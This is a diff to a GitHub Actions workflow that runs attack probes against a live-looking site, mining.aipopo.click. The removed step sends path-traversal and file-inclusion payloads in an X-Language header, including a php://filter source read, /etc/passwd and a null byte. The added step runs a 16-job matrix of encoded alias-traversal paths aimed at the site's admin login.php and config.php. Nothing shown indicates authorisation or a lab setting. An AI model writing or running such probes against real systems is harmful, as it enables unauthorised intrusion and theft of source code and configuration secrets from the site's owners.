@@ -4,14 +4,22 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
+    strategy:
+      max-parallel: 16
+      matrix:
+        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15]
     steps:
-      - name: lang
+      - name: alias
+        env:
+          IDX: ${{ matrix.idx }}
         run: |
           python3 - <<'PY'
-          import requests
-          B='https://mining.aipopo.click/api/wallet/prices'
-          vals=['en','zh-CN','../../backend/admin/login','../../backend/admin/login.php','php://filter/convert.base64-encode/resource=../../backend/admin/login.php','....//....//backend/admin/login','/etc/passwd','en.php\x00']
-          for v in vals:
-              r=requests.get(B,headers={'X-Language':v},timeout=10)
-              print('LANG',repr(v),r.status_code,len(r.content),r.text[:250].replace('\n',' '),flush=True)
+          import os,requests
+          B='https://mining.aipopo.click'
+          ps=['/assets../backend/admin/login.php','/assets..%2fbackend/admin/login.php','/assets/%2e%2e/backend/admin/login.php','/assets/..%2fbackend/admin/login.php','/assets..%252fbackend/admin/login.php','/assets;/../backend/admin/login.php','/assets%2f..%2fbackend%2fadmin%2flogin.php','/assets/../../backend/admin/login.php','/static../backend/admin/login.php','/js../backend/admin/login.php','/api../backend/admin/login.php','/favicon.svg/../backend/admin/login.php','/assets../admin/login.php','/assets..%2fadmin/login.php','/assets/..%2fadmin/login.php','/assets../backend/admin/config.php']
+          p=ps[int(os.environ['IDX'])]
+          try:
+            r=requests.get(B+p,timeout=15)
+            print('ALIAS',os.environ['IDX'],p,r.status_code,len(r.content),r.headers.get('content-type'),r.text[:220].replace('\n',' '),flush=True)
+          except Exception as e: print('ALIAS',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
           PY
